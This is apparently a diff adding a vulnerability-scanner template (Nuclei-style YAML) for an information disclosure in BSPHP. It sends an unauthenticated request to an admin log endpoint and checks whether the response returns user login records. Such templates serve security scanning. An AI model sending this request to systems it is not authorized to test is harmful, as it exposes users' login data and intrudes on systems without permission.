@@ -1,0 +1,30 @@
+id: bsphp-info
+info:
+  name: BSPHP - Information Disclosure
+  severity: low
+  tags:
+  - bsphp
+  - info
+  - disclosure
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/admin/index.php?m=admin&c=log&a=table_json&json=get&soso_ok=1&t=user_login_log&page=1&limit=10&bsphptime=1600407394176&soso_id=1&soso=&DESC=0'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '{"data":'
+    - '"id"'
+    - '"user"'
+  - type: word
+    part: all
+    condition: or
+    words:
+    - application/json
+  - type: status
+    status:
+    - 200
